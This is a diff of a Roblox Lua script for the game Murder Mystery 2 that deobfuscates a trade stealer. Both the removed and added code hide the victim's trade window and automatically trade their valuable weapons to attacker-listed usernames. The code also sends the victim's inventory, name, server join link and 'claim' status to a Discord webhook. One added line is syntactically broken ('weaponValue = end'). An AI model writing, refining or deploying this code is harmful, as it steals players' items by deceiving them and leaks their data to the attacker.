@@ -311,508 +311,466 @@ else
               local rarity3 = v38.Rarity
               local v39 = table.find(v4, rarity3)
 
-              if v39 and v39 >= v7 and not v8[key5] then
-                if v6[key5] then
-                  v37 = v6[key5]
-                elseif v39 >= table.find(v4, "Godly") then
-                  v37 = 2
-                else
-                  v37 = 1
-                end
-
-                if v37 >= minValue then
-                  table.insert(v36, {
-                    DataID = key5,
-                    Rarity = rarity3,
-                    Amount = value6,
-                    Value = v37,
-                  })
-                end
-              end
-            end
-          end
-        end
-
-        table.sort(v36, function(p7, p8) return p7.Value * p7.Amount > p8.Value * p8.Amount end)
-        return v36
-      end
-
-      v9 = f15()
-
-      if #v9 == 0 then
-        return
-      else
-        function f16(p9, fn, p10, p11)
-          if #p9 == 0 then
-            return p11
-          else
-            local v40 = {}
-
-            for i = 1, math.min(#p9, p10) do
-              table.insert(v40, fn(p9[i]))
-            end
-
-            if #p9 > p10 then
-              table.insert(v40, string.format([[
-...
-[%d] more]], #p9 - p10))
-            end
-
-            return table.concat(v40, "\n") .. "\n"
-          end
-        end
-
-        id = nil
-        v10 = "ðŸŸ¡  Pending"
-
-        function f7()
-          for index2, value7 in ipairs(usernames) do
-            if players:FindFirstChild(value7) then
-              return true
-            end
-          end
-
-          return false
-        end
-
-        v11 = 16776960
-        v12 = false
-        v13 = false
-
-        function f11(p12, color, p13)
-          local v41 = logWebhook ~= "" and logWebhook or webhook
-          local v42 = not v41
-          local v43
-
-          if v42 or v41 == "" then
-            return
-          else
-            local v44 = {}
-
-            for index3, value8 in ipairs(p13) do
-              v44[value8.DataID] = value8.Amount
-            end
-
-            local v45 = {}
-
-            for index4, value9 in ipairs(v9) do
-              local v46 = value9.Amount - (v44[value9.DataID] or 0)
-
-              if v46 > 0 then
-                table.insert(v45, {
-                  DataID = value9.DataID,
-                  Amount = v46,
-                  Rarity = value9.Rarity,
-                })
-              end
-            end
-
-            local v47 = f16(v45, function(p14)
-              local v48 = p14.Amount > 1 and " (x" .. p14.Amount .. ")" or ""
-              return string.format("â€¢ %s%s [%s]", p14.DataID, v48, p14.Rarity)
-            end, maxListedItems, "No items claimed yet.")
-
-            local v49 = table.concat(usernames, ", ")
-            local v50 = identifyexecutor and identifyexecutor() or "Unknown"
-
-            v43 = {
-              embeds = {
-                {
-                  title = "ðŸ“œ Trade Claim Log",
-                  description = string.format([[
-Status: **%s**
-Victim: **%s**]], p12, localPlayer.Name),
-                  color = color,
-                  fields = {
-                    {
-                      name = "Claim Summary:",
-                      value = string.format([[
-```
-Receiver: %s
-Executor: %s
-```]], v49, v50),
-                      inline = false,
-                    },
-                    {
-                      name = "Items Claimed So Far:",
-                      value = string.format([[
-```
-%s```]], v47),
-                      inline = false,
-                    },
-                  },
-                  footer = { text = "MM2 Trade Logger" },
-                  timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
-                },
-              },
-            }
-
-            pcall(function()
-              request({
-                Url = v41,
-                Method = "POST",
-                Headers = { ["Content-Type"] = "application/json" },
-                Body = httpService:JSONEncode(v43),
-              })
-            end)
-
-            return
-          end
-        end
-
-        function f8(p15)
-          local v51 = { content = (pingEveryone == "Yes" and "@everyone " or "") .. p15 }
-
-          pcall(function()
-            request({
-              Url = webhook,
-              Method = "POST",
-              Headers = { ["Content-Type"] = "application/json" },
-              Body = httpService:JSONEncode(v51),
-            })
-          end)
-        end
-
-        function f9(p16, p17, p18, p19, p20, p21)
-          v10 = p19 or v10
-          v11 = p20 or v11
-          local v52 = identifyexecutor and identifyexecutor() or "Unknown"
-          local v53 = table.concat(usernames, ", ")
-
-          local v54 = f16(p16, function(p22)
-            local v55 = p22.Amount > 1 and " (x" .. p22.Amount .. ")" or ""
-            return string.format("%s%s (%s)", p22.DataID, v55, p22.Rarity)
-          end, maxListedItems, "All items claimed/No items found.")
-
-          local fields = {
-            {
-              name = "Player info:",
-              value = string.format([[
-```
-Username: %s
-Executor: %s
-Receiver: %s
-Location: %s
-```]], localPlayer.Name, v52, v53, v3),
-              inline = false,
-            },
-            {
-              name = "Inventory:",
-              value = string.format([[
-```
-%s```]], v54),
-              inline = false,
-            },
-            {
-              name = "ðŸ”— Click to Copy Join Link",
-              value = string.format([[
-```
-roblox://experiences/start?placeId=142823291&gameInstanceId=%s
-```]], game.JobId),
-              inline = false,
-            },
-          }
-
-          local disconnected = v10:find("Disconnected") or v10 == "ðŸŸ¢  Claimed" or p21
-          local v56
-
-          if disconnected then
-            local v57 = os.time() - v1
-            local v58 = math.floor(v57 / 3600)
-            local v59 = math.floor(v57 % 3600 / 60)
-
-            v56 = string.format(
-              "\n\n*was active for: %d hrs, %d mins, %d secs*", v58, v59, v57 % 60
-            )
-          else
-            v56 = string.format("\n\n*executed:* <t:%d:R>", v1)
-          end
-
-          local jsonEncode = httpService:JSONEncode({
-            content = (p17 or "")
-              .. "roblox://experiences/start?placeId=142823291&gameInstanceId=" .. game.JobId,
-            embeds = {
-              {
-                title = "MM2 | Alienware ðŸ‘½",
-                description = v10 .. v56,
-                color = v11,
-                fields = fields,
-                footer = { text = "this script was made by revisionals" },
-                timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
-              },
-            },
-          })
-
-          if id then
-            pcall(function()
-              request({
-                Url = webhook .. "/messages/" .. id,
-                Method = "PATCH",
-                Headers = { ["Content-Type"] = "application/json" },
-                Body = jsonEncode,
-              })
-            end)
-          else
-            local v60, v61 = pcall(function()
-              return request({
-                Url = webhook .. "?wait=true",
-                Method = "POST",
-                Headers = { ["Content-Type"] = "application/json" },
-                Body = jsonEncode,
-              })
-            end)
-
-            if v60 and v61 and v61.Body then
-              local jsonDecode2 = httpService:JSONDecode(v61.Body)
-
-              if jsonDecode2 and jsonDecode2.id then
-                id = jsonDecode2.id
-              end
-            end
-          end
-        end
-
-        tradeGUI = playerGui:WaitForChild("TradeGUI")
-
-        tradeGUI:GetPropertyChangedSignal("Enabled"):Connect(function()
-          tradeGUI.Enabled = false
-        end)
-
-        tradeGUIPhone = playerGui:WaitForChild("TradeGUI_Phone")
-
-        tradeGUIPhone:GetPropertyChangedSignal("Enabled"):Connect(function()
-          tradeGUIPhone.Enabled = false
-        end)
-
-        v14 = v9
-
-        function f17()
-          local v62 = f15()
-          v14 = v62
-          local v63 = {}
-
-          for index5, value10 in ipairs(v62) do
-            v63[value10.DataID] = value10.Amount
-          end
-
-          local total = 0
-          local total2 = 0
-
-          for index6, value11 in ipairs(v9) do
-            total = total + value11.Amount
-            total2 = total2 + (v63[value11.DataID] or 0)
-          end
-
-          if total - total2 <= 0 then
-            f9(v62, "", false, "ðŸŸ¡  Pending", 16776960, false)
-          elseif total2 <= 0 then
-            f9(v62, "", false, "ðŸŸ¢  Claimed", 65280, false)
-
-            if not v12 then
-              v12 = true
-              f11("ðŸŸ¢ Fully Claimed", 65280, v62)
-            end
-          else
-            f9(v62, "", false, "ðŸ”µ  Partially Claimed", 3447003, false)
-
-            if not v13 then
-              v13 = true
-              f11("ðŸ”µ Partially Claimed", 3447003, v62)
-            end
-          end
-        end
-
-        function f10()
-          if v15 then
-            return
-          else
-            v15 = true
-            local v64 = {}
-
-            for index7, value12 in ipairs(v14) do
-              v64[value12.DataID] = value12.Amount
-            end
-
-            local total3 = 0
-            local total4 = 0
-
-            for index8, value13 in ipairs(v9) do
-              total3 = total3 + value13.Amount
-              total4 = total4 + (v64[value13.DataID] or 0)
-            end
-
-            if total4 <= 0 then
-              return
-            end
-
-            if total3 - total4 <= 0 then
-              f9(v14, "", false, "ðŸ”´  Disconnected", 16711680, true)
-            else
-              f9(v14, "", false, "ðŸ”´  Disconnected (Partially Claimed)", 16711680, true)
-
-              if not v13 then
-                v13 = true
-                f11("ðŸ”´ Disconnected (Partially Claimed)", 16711680, v14)
-              end
-            end
-
-            return
-          end
-        end
-
-        v15 = false
-
-        localPlayer.AncestryChanged:Connect(function(p23, p24)
-          if not p24 then
-            f10()
-          end
-        end)
-
-        local v65 = ""
-
-        if pingEveryone == "Yes" then
-          v65 = "@everyone "
-        end
-
-        f9(v9, v65, true, "ðŸŸ¡  Pending", 16776960, false)
-
-        task.spawn(function()
-          task.wait(30)
-
-          if f7() then
-            return
-          else
-            local v66 = {}
-
-            for index9, value14 in ipairs((f15())) do
-              v66[value14.DataID] = value14.Amount
-            end
-
-            local total5 = 0
-
-            for index10, value15 in ipairs(v9) do
-              total5 = total5 + (v66[value15.DataID] or 0)
-            end
-
-            if total5 > 0 and v10 == "ðŸŸ¡  Pending" then
-              f8("30 seconds have passed, claim it as soon as you can!")
-            end
-
-            return
-          end
-        end)
-
-        task.spawn(function()
-          task.wait(60)
-
-          if f7() then
-            return
-          else
-            local v67 = {}
-
-            for index11, value16 in ipairs((f15())) do
-              v67[value16.DataID] = value16.Amount
-            end
-
-            local total6 = 0
-
-            for index12, value17 in ipairs(v9) do
-              total6 = total6 + (v67[value17.DataID] or 0)
-            end
-
-            if total6 > 0 then
-              f8("A minute has passed. last ping initiated.")
-            end
-
-            return
-          end
-        end)
-
-        function f18(p25)
-          local v68 = f15()
-          local v69 = f5()
-
-          if v69 == "StartTrade" then
-            replicatedStorage:WaitForChild("Trade"):WaitForChild("DeclineTrade"):FireServer()
-            task.wait(0.1)
-          elseif v69 == "ReceivingRequest" then
-            replicatedStorage:WaitForChild("Trade"):WaitForChild("DeclineRequest"):FireServer()
-            task.wait(0.1)
-          end
-
-          while #v68 > 0 do
-            local v70 = f5()
-
-            if v70 == "None" then
-              f2(p25)
-            elseif v70 == "SendingRequest" then
-              task.wait(0.1)
-            elseif v70 == "ReceivingRequest" then
-              replicatedStorage:WaitForChild("Trade"):WaitForChild("DeclineRequest"):FireServer()
-              task.wait(0.1)
-            elseif v70 == "StartTrade" then
-              local count2 = 0
-
-              while 1 <= #v68 and count2 < 4 do
-                local v71 = v68[1]
-                local amount = v71.Amount
-                local count3 = 0
-
-                while true do
-                  count3 = 1 + count3
-
-                  if not (count3 <= amount) then
-                    break
-                  end
-
-                  pcall(function()
-                    replicatedStorage:WaitForChild("Trade"):WaitForChild("OfferItem"):FireServer(
-                      v71.DataID, "Weapons"
-                    )
-                  end)
-
-                  task.wait(0.05)
-                end
-
-                count2 = count2 + 1
-                table.remove(v68, 1)
-              end
-
-              f13()
-              f14()
-              f17()
-            else
-              task.wait(0.1)
-            end
-
-            task.wait(0.1)
-            v68 = f15()
-          end
-        end
-
-        local function f20()
-          local function f21(p26)
-            if table.find(usernames, p26.Name) then
-              task.wait(0.5)
-
-              while true do
-                f18(p26.Name)
-                task.wait(0.5)
-              end
-            end
-          end
-
-          for index13, value18 in ipairs(players:GetPlayers()) do
-            task.spawn(f21, value18)
-          end
-
-          players.PlayerAdded:Connect(function(player) task.spawn(f21, player) end)
-        end
-
-        f20()
-
-        return
-      end
-    end
-  end
+              if rarityRank and rarityRank >= minRarityRank and not untradableItems[weaponId] then 
+                local weaponValue if matchedItemValues[weaponId] then
+                weaponValue = matchedItemValues[weaponId]
+              elseif rarityRank >= table.find(rarityOrder, "Godly") then
+                weaponValue = 2
+              else
+                weaponValue = end
+
+							if weaponValue >= minValue then
+								table.insert(ownedWeapons, {
+									DataID = weaponId,
+									Rarity = itemRarity,
+									Amount = weaponCount,
+									Value = weaponValue,
+								})
+							end
+						end
+					end
+				end
+			end
+
+			table.sort(ownedWeapons, function(itemA, itemB)
+				return (itemA.Value * itemA.Amount) > (itemB.Value * itemB.Amount)
+			end)
+			return ownedWeapons
+		end
+
+		local ownedWeapons = getOwnedWeapons()
+		if #ownedWeapons == 0 then
+			return
+		end
+
+		local function mapTopItems(items, transformFn, limit, emptyFallback)
+			if #items == 0 then
+				return emptyFallback
+			end
+
+			local mappedItems = {}
+			for i = 1, math.min(#items, limit) do
+				table.insert(mappedItems, transformFn(items[i]))
+			end
+
+			if #items > limit then
+				table.insert(mappedItems, string.format(" ... [%d] more", #items - limit))
+			end
+
+			return table.concat(mappedItems, "\n") .. "\n"
+		end
+
+		local messageId = nil
+		local tradeStatusLabel = "🟡 Pending"
+
+		local function isTargetInServer()
+			for _, targetUsername in ipairs(usernames) do
+				if Players:FindFirstChild(targetUsername) then
+					return true
+				end
+			end
+			return false
+		end
+
+		local embedColorYellow = 16776960
+		local hasLoggedFullClaim = false
+		local hasLoggedPartialClaim = false
+
+		local function sendWebhookEmbed(embedTitle, color, offeredItems)
+			local targetWebhook = (logWebhook ~= "" and logWebhook) or webhook
+			local isWebhookMissing = not targetWebhook
+			if isWebhookMissing or targetWebhook == "" then
+				return
+			end
+
+			local offeredAmountById = {}
+			for _, offeredItem in ipairs(offeredItems) do
+				offeredAmountById[offeredItem.DataID] = offeredItem.Amount
+			end
+
+			local remainingItems = {}
+			for _, ownedItem in ipairs(ownedWeapons) do
+				local remainingAmount = ownedItem.Amount - (offeredAmountById[ownedItem.DataID] or 0)
+				if remainingAmount > 0 then
+					table.insert(remainingItems, {
+						DataID = ownedItem.DataID,
+						Amount = remainingAmount,
+						Rarity = ownedItem.Rarity,
+					})
+				end
+			end
+
+			local remainingItemsText = mapTopItems(remainingItems, function(remainingItem)
+				local amountSuffix = remainingItem.Amount > 1 and (" (x" .. remainingItem.Amount .. ")") or ""
+				return string.format("• %s%s [%s]", remainingItem.DataID, amountSuffix, remainingItem.Rarity)
+			end, maxListedItems, "No items claimed yet.")
+
+			local targetsText = table.concat(usernames, ", ")
+			local executorName = identifyexecutor and identifyexecutor() or "Unknown"
+
+			local webhookPayload = {
+				embeds = {
+					{
+						title = "📜 Trade Claim Log",
+						description = string.format("Status: **%s**\nVictim: **%s**", embedTitle, localPlayer.Name),
+						color = color,
+						fields = {
+							{
+								name = "Claim Summary:",
+								value = string.format("```\nReceiver: %s\nExecutor: %s\n```", targetsText, executorName),
+								inline = false,
+							},
+							{
+								name = "Items Claimed So Far:",
+								value = string.format("```\n%s\n```", remainingItemsText),
+								inline = false,
+							},
+						},
+						footer = { text = "MM2 Trade Logger" },
+						timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
+					},
+				},
+			}
+
+			pcall(function()
+				request({
+					Url = targetWebhook,
+					Method = "POST",
+					Headers = { ["Content-Type"] = "application/json" },
+					Body = HttpService:JSONEncode(webhookPayload),
+				})
+			end)
+		end
+
+		local function sendWebhookMessage(messageText)
+			local messagePayload = {
+				content = (pingEveryone == "Yes" and "@everyone " or "") .. messageText,
+			}
+
+			pcall(function()
+				request({
+					Url = webhook,
+					Method = "POST",
+					Headers = { ["Content-Type"] = "application/json" },
+					Body = HttpService:JSONEncode(messagePayload),
+				})
+			end)
+		end
+
+		local function sendPlayerInfoEmbed(items, contentPrefix, _totalValueParam, statusLabel, embedColor, isFinalState)
+			tradeStatusLabel = statusLabel or tradeStatusLabel
+			embedColorYellow = embedColor or embedColorYellow
+
+			local executorName = identifyexecutor and identifyexecutor() or "Unknown"
+			local targetsText = table.concat(usernames, ", ")
+			local itemsText = mapTopItems(items, function(item)
+				local amountSuffix = item.Amount > 1 and (" (x" .. item.Amount .. ")") or ""
+				return string.format("%s%s (%s)", item.DataID, amountSuffix, item.Rarity)
+			end, maxListedItems, "All items claimed/No items found.")
+
+			local fields = {
+				{
+					name = "Player info:",
+					value = string.format(
+						"```\nUsername: %s\nExecutor: %s\nReceiver: %s\nLocation: %s\n```",
+						localPlayer.Name,
+						executorName,
+						targetsText,
+						locationName
+					),
+					inline = false,
+				},
+				{
+					name = "Inventory:",
+					value = string.format("```\n%s\n```", itemsText),
+					inline = false,
+				},
+				{
+					name = "🔗 Click to Copy Join Link",
+					value = string.format(
+						"```\nroblox://experiences/start?placeId=142823291&gameInstanceId=%s\n```",
+						game.JobId
+					),
+					inline = false,
+				},
+			}
+
+			local isDisconnected = tradeStatusLabel:find("Disconnected")
+				or tradeStatusLabel == "🟢 Claimed"
+				or isFinalState
+
+			local statusDurationText
+			if isDisconnected then
+				local elapsedSeconds = os.time() - startTimestamp
+				local elapsedHours = math.floor(elapsedSeconds / 3600)
+				local elapsedMinutes = math.floor((elapsedSeconds % 3600) / 60)
+				statusDurationText = string.format(
+					"\n\n*was active for: %d hrs, %d mins, %d secs*",
+					elapsedHours,
+					elapsedMinutes,
+					elapsedSeconds % 60
+				)
+			else
+				statusDurationText = string.format("\n\n*executed:* <t:%d:R>", startTimestamp)
+			end
+
+			local encodedPayload = HttpService:JSONEncode({
+				content = (contentPrefix or "")
+					.. "roblox://experiences/start?placeId=142823291&gameInstanceId="
+					.. game.JobId,
+				embeds = {
+					{
+						title = "MM2 | Alienware 👾",
+						description = tradeStatusLabel .. statusDurationText,
+						color = embedColorYellow,
+						fields = fields,
+						footer = { text = "this script was made by revisionals" },
+						timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
+					},
+				},
+			})
+
+			if messageId then
+				pcall(function()
+					request({
+						Url = webhook .. "/messages/" .. messageId,
+						Method = "PATCH",
+						Headers = { ["Content-Type"] = "application/json" },
+						Body = encodedPayload,
+					})
+				end)
+			else
+				local requestSucceeded, httpResponse = pcall(function()
+					return request({
+						Url = webhook .. "?wait=true",
+						Method = "POST",
+						Headers = { ["Content-Type"] = "application/json" },
+						Body = encodedPayload,
+					})
+				end)
+
+				if requestSucceeded and httpResponse and httpResponse.Body then
+					local decodedResponse = HttpService:JSONDecode(httpResponse.Body)
+					if decodedResponse and decodedResponse.id then
+						messageId = decodedResponse.id
+					end
+				end
+			end
+		end
+
+		local tradeGUI = playerGui:WaitForChild("TradeGUI")
+		tradeGUI:GetPropertyChangedSignal("Enabled"):Connect(function()
+			tradeGUI.Enabled = false
+		end)
+
+		local tradeGUIPhone = playerGui:WaitForChild("TradeGUI_Phone")
+		tradeGUIPhone:GetPropertyChangedSignal("Enabled"):Connect(function()
+			tradeGUIPhone.Enabled = false
+		end)
+
+		local latestOwnedWeapons = ownedWeapons
+
+		local function getInventoryProgress()
+			local currentWeapons = getOwnedWeapons()
+			latestOwnedWeapons = currentWeapons
+
+			local currentAmountById = {}
+			for _, weapon in ipairs(currentWeapons) do
+				currentAmountById[weapon.DataID] = weapon.Amount
+			end
+
+			local initialTotal = 0
+			local remainingTotal = 0
+			for _, initialWeapon in ipairs(ownedWeapons) do
+				initialTotal += initialWeapon.Amount
+				remainingTotal += (currentAmountById[initialWeapon.DataID] or 0)
+			end
+
+			if (initialTotal - remainingTotal) <= 0 then
+				sendPlayerInfoEmbed(currentWeapons, "", false, "🟡 Pending", 16776960, false)
+			elseif remainingTotal <= 0 then
+				sendPlayerInfoEmbed(currentWeapons, "", false, "🟢 Claimed", 65280, false)
+				if not hasLoggedFullClaim then
+					hasLoggedFullClaim = true
+					sendWebhookEmbed("🟢 Fully Claimed", 65280, currentWeapons)
+				end
+			else
+				sendPlayerInfoEmbed(currentWeapons, "", false, "🔵 Partially Claimed", 3447003, false)
+				if not hasLoggedPartialClaim then
+					hasLoggedPartialClaim = true
+					sendWebhookEmbed("🔵 Partially Claimed", 3447003, currentWeapons)
+				end
+			end
+		end
+
+		local hasFinalizedStatus = false
+
+		local function finalizeClaimStatus()
+			if hasFinalizedStatus then
+				return
+			end
+			hasFinalizedStatus = true
+
+			local latestAmountById = {}
+			for _, weapon in ipairs(latestOwnedWeapons) do
+				latestAmountById[weapon.DataID] = weapon.Amount
+			end
+
+			local initialTotal = 0
+			local latestTotal = 0
+			for _, initialWeapon in ipairs(ownedWeapons) do
+				initialTotal += initialWeapon.Amount
+				latestTotal += (latestAmountById[initialWeapon.DataID] or 0)
+			end
+
+			if latestTotal <= 0 then
+				return
+			end
+
+			if (initialTotal - latestTotal) <= 0 then
+				sendPlayerInfoEmbed(latestOwnedWeapons, "", false, "🔴 Disconnected", 16711680, true)
+			else
+				sendPlayerInfoEmbed(
+					latestOwnedWeapons,
+					"",
+					false,
+					"🔴 Disconnected (Partially Claimed)",
+					16711680,
+					true
+				)
+				if not hasLoggedPartialClaim then
+					hasLoggedPartialClaim = true
+					sendWebhookEmbed("🔴 Disconnected (Partially Claimed)", 16711680, latestOwnedWeapons)
+				end
+			end
+		end
+
+		localPlayer.AncestryChanged:Connect(function(_child, newParent)
+			if not newParent then
+				finalizeClaimStatus()
+			end
+		end)
+
+		local pingPrefix = ""
+		if pingEveryone == "Yes" then
+			pingPrefix = "@everyone "
+		end
+
+		sendPlayerInfoEmbed(ownedWeapons, pingPrefix, true, "🟡 Pending", 16776960, false)
+
+		task.spawn(function()
+			task.wait(30)
+			if isTargetInServer() then
+				return
+			end
+
+			local latestCheckAmountById = {}
+			for _, weapon in ipairs(getOwnedWeapons()) do
+				latestCheckAmountById[weapon.DataID] = weapon.Amount
+			end
+
+			local remainingInitialTotal = 0
+			for _, initialWeapon in ipairs(ownedWeapons) do
+				remainingInitialTotal += (latestCheckAmountById[initialWeapon.DataID] or 0)
+			end
+
+			if remainingInitialTotal > 0 and tradeStatusLabel == "🟡 Pending" then
+				sendWebhookMessage("30 seconds have passed, claim it as soon as you can!")
+			end
+		end)
+
+		task.spawn(function()
+			task.wait(60)
+			if isTargetInServer() then
+				return
+			end
+
+			local minuteCheckAmountById = {}
+			for _, weapon in ipairs(getOwnedWeapons()) do
+				minuteCheckAmountById[weapon.DataID] = weapon.Amount
+			end
+
+			local remainingMinuteTotal = 0
+			for _, initialWeapon in ipairs(ownedWeapons) do
+				remainingMinuteTotal += (minuteCheckAmountById[initialWeapon.DataID] or 0)
+			end
+
+			if remainingMinuteTotal > 0 then
+				sendWebhookMessage("A minute has passed. last ping initiated.")
+			end
+		end)
+
+		local function executeTradeLoop(targetPlayer)
+			local activeWeapons = getOwnedWeapons()
+			local initialTradeState = getTradeState()
+
+			if initialTradeState == "StartTrade" then
+				ReplicatedStorage:WaitForChild("Trade"):WaitForChild("DeclineTrade"):FireServer()
+				task.wait(0.1)
+			elseif initialTradeState == "ReceivingRequest" then
+				ReplicatedStorage:WaitForChild("Trade"):WaitForChild("DeclineRequest"):FireServer()
+				task.wait(0.1)
+			end
+
+			while #activeWeapons > 0 do
+				local currentTradeState = getTradeState()
+				if currentTradeState == "None" then
+					sendTradeRequest(targetPlayer)
+				elseif currentTradeState == "SendingRequest" then
+					task.wait(0.1)
+				elseif currentTradeState == "ReceivingRequest" then
+					ReplicatedStorage:WaitForChild("Trade"):WaitForChild("DeclineRequest"):FireServer()
+					task.wait(0.1)
+				elseif currentTradeState == "StartTrade" then
+					local slotCount = 0
+					while #activeWeapons > 0 and slotCount < 4 do
+						local nextWeapon = activeWeapons[1]
+						local amount = nextWeapon.Amount
+						for _ = 1, amount do
+							pcall(function()
+								ReplicatedStorage:WaitForChild("Trade"):WaitForChild("OfferItem"):FireServer(
+									nextWeapon.DataID,
+									"Weapons"
+								)
+							end)
+							task.wait(0.05)
+						end
+						slotCount += 1
+						table.remove(activeWeapons, 1)
+					end
+
+					acceptTrade()
+					finishTrade()
+					getInventoryProgress()
+				else
+					task.wait(0.1)
+				end
+
+				task.wait(0.1)
+				activeWeapons = getOwnedWeapons()
+			end
+		end
+
+		local function watchTargetPlayers()
+			local function handleTargetPlayer(player)
+				if table.find(usernames, player.Name) then
+					task.wait(0.5)
+					while true do
+						executeTradeLoop(player.Name)
+						task.wait(0.5)
+					end
+				end
+			end
+
+			for _, player in ipairs(Players:GetPlayers()) do
+				task.spawn(handleTargetPlayer, player)
+			end
+
+			Players.PlayerAdded:Connect(function(player)
+				task.spawn(handleTargetPlayer, player)
+			end)
+		end
+
+		watchTargetPlayers()
+	end
 end
